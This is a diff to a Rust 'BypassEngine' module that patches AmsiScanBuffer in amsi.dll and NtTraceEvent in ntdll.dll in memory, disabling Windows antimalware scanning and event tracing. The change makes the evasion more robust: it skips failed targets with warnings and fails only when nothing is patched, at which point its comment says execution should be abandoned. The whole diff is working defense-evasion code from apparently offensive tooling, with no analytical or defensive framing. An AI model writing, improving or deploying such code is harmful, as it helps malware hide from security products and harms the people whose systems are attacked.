@@ -42,6 +42,11 @@ pub enum BypassError {
     /// `VirtualProtect` failed; the `u32` field is the Win32 last-error code.
     #[error("VirtualProtect failed (last_error={0})")]
     VirtualProtect(u32),
+
+    /// 所有目标都没打上补丁（`amsi.dll` 缺失、函数找不到、`VirtualProtect` 失败）。
+    /// 至少要打上一个才算绕过成功，否则调用方应当放弃本次执行。
+    #[error("no bypass target was patched")]
+    NoTargetsPatched,
 }
 
 /// A single applied patch — stores the original bytes for later restoration.
@@ -95,14 +100,12 @@ impl BypassEngine {
     ///
     /// On Windows, patches `AmsiScanBuffer` in `amsi.dll` and `NtTraceEvent`
     /// in `ntdll.dll`. Returns the number of patches successfully applied
-    /// (0 – 2).
+    /// (1 – 2).
+    ///
+    /// 尽力而为：单个目标失败只记 warn 并继续下一个，不会因为 AMSI 缺失就
+    /// 连 ETW 一起放弃；一个都没打上才返回 [`BypassError::NoTargetsPatched`]。
     ///
     /// On non-Windows builds, returns `Ok(0)` immediately.
-    ///
-    /// # Errors
-    ///
-    /// Returns [`BypassError`] if a required module or function cannot be
-    /// located, or if `VirtualProtect` fails.
     pub fn apply(&mut self) -> Result<usize, BypassError> {
         #[cfg(windows)]
         {
@@ -173,41 +176,42 @@ mod imp {
         // copies it internally.
         let amsi_mod = unsafe { LoadLibraryA(c"amsi.dll".as_ptr().cast()) };
         if amsi_mod.is_null() {
-            return Err(BypassError::GetModule("amsi.dll"));
-        }
-
-        // SAFETY: amsi_mod is a valid module handle; "AmsiScanBuffer\0" is
-        // null-terminated ASCII.
-        let amsi_scan = unsafe { GetProcAddress(amsi_mod, c"AmsiScanBuffer".as_ptr().cast()) };
-        match amsi_scan {
-            Some(proc) => {
-                let addr = proc as usize;
-                apply_patch(addr, &PATCH_AMSI, engine)?;
-                count += 1;
+            tracing::warn!("bypass: amsi.dll 加载失败，跳过 AMSI 补丁");
+        } else {
+            // SAFETY: amsi_mod is a valid module handle; "AmsiScanBuffer" is
+            // null-terminated ASCII.
+            let amsi_scan = unsafe { GetProcAddress(amsi_mod, c"AmsiScanBuffer".as_ptr().cast()) };
+            match amsi_scan {
+                Some(proc) => match apply_patch(proc as usize, &PATCH_AMSI, engine) {
+                    Ok(()) => count += 1,
+                    Err(error) => tracing::warn!(%error, "bypass: AmsiScanBuffer 补丁失败，跳过"),
+                },
+                None => tracing::warn!("bypass: 找不到 AmsiScanBuffer，跳过"),
             }
-            None => return Err(BypassError::GetProc("AmsiScanBuffer")),
         }
 
         // ── ETW bypass ────────────────────────────────────────────────────
         // `ntdll.dll` is always mapped into every process.
-        // SAFETY: "ntdll.dll\0" is null-terminated ASCII.
+        // SAFETY: "ntdll.dll" is null-terminated ASCII.
         let ntdll = unsafe { GetModuleHandleA(c"ntdll.dll".as_ptr().cast()) };
         if ntdll.is_null() {
-            return Err(BypassError::GetModule("ntdll.dll"));
-        }
-
-        // SAFETY: ntdll is a valid module handle; "NtTraceEvent\0" is
-        // null-terminated ASCII.
-        let nt_trace = unsafe { GetProcAddress(ntdll, c"NtTraceEvent".as_ptr().cast()) };
-        match nt_trace {
-            Some(proc) => {
-                let addr = proc as usize;
-                apply_patch(addr, &PATCH_ETW, engine)?;
-                count += 1;
+            tracing::warn!("bypass: ntdll.dll 句柄为空，跳过 ETW 补丁");
+        } else {
+            // SAFETY: ntdll is a valid module handle; "NtTraceEvent" is
+            // null-terminated ASCII.
+            let nt_trace = unsafe { GetProcAddress(ntdll, c"NtTraceEvent".as_ptr().cast()) };
+            match nt_trace {
+                Some(proc) => match apply_patch(proc as usize, &PATCH_ETW, engine) {
+                    Ok(()) => count += 1,
+                    Err(error) => tracing::warn!(%error, "bypass: NtTraceEvent 补丁失败，跳过"),
+                },
+                None => tracing::warn!("bypass: 找不到 NtTraceEvent，跳过"),
             }
-            None => return Err(BypassError::GetProc("NtTraceEvent")),
         }
 
+        if count == 0 {
+            return Err(BypassError::NoTargetsPatched);
+        }
         tracing::info!(count, "bypass patches applied");
         Ok(count)
     }
